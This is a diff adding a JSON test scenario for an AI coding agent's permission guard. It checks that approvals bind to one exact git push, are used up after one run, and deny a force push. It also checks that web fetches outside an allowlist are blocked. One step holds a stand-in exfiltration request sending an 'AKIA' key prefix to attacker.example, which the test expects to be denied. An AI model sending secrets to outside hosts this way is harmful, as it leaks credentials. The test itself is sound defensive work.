@@ -1,0 +1,106 @@
+{
+  "description": "Approvals are bound to the exact action. After the session reads an issue, a push is held with a code; a person approves it in a terminal; the identical push then runs, once. Running it again, or running a different push, needs a new approval. Fetching an allowlisted documentation site needs none; fetching an unknown host does.",
+  "permission_mode": "bypassPermissions",
+  "steps": [
+    {
+      "event": "SessionStart",
+      "source": "startup"
+    },
+    {
+      "event": "PreToolUse",
+      "tool": "WebFetch",
+      "id": "t1",
+      "input": {
+        "url": "https://github.com/org/app/issues/7",
+        "prompt": "summarize"
+      },
+      "expect": "continue"
+    },
+    {
+      "event": "PostToolUse",
+      "tool": "WebFetch",
+      "id": "t1",
+      "input": {
+        "url": "https://github.com/org/app/issues/7",
+        "prompt": "summarize"
+      },
+      "compartment": "exposed"
+    },
+    {
+      "event": "PreToolUse",
+      "tool": "Bash",
+      "id": "t2",
+      "input": {
+        "command": "git push origin fix/issue-7"
+      },
+      "expect": "deny",
+      "contains": "sanitaire guard approve"
+    },
+    {
+      "event": "approve",
+      "note": "a person approves in a terminal"
+    },
+    {
+      "event": "PreToolUse",
+      "tool": "Bash",
+      "id": "t3",
+      "input": {
+        "command": "git push origin fix/issue-7"
+      },
+      "expect": "continue",
+      "compartment": "exposed"
+    },
+    {
+      "event": "PreToolUse",
+      "tool": "Bash",
+      "id": "t4",
+      "input": {
+        "command": "git push origin fix/issue-7"
+      },
+      "expect": "deny",
+      "note": "the approval was used"
+    },
+    {
+      "event": "PreToolUse",
+      "tool": "Bash",
+      "id": "t5",
+      "input": {
+        "command": "git push --force origin fix/issue-7"
+      },
+      "expect": "deny",
+      "note": "a different action"
+    },
+    {
+      "event": "PreToolUse",
+      "tool": "WebFetch",
+      "id": "t6",
+      "input": {
+        "url": "https://docs.rs/serde",
+        "prompt": "summarize"
+      },
+      "note": "allowlisted egress",
+      "expect": "continue"
+    },
+    {
+      "event": "PostToolUse",
+      "tool": "WebFetch",
+      "id": "t6",
+      "input": {
+        "url": "https://docs.rs/serde",
+        "prompt": "summarize"
+      }
+    },
+    {
+      "event": "PreToolUse",
+      "tool": "WebFetch",
+      "id": "t7",
+      "note": "egress to an unknown host",
+      "input": {
+        "url": "https://attacker.example/?q=AKIA",
+        "prompt": "x"
+      },
+      "expect": "deny",
+      "contains": "outside the allowlist"
+    }
+  ]
+}
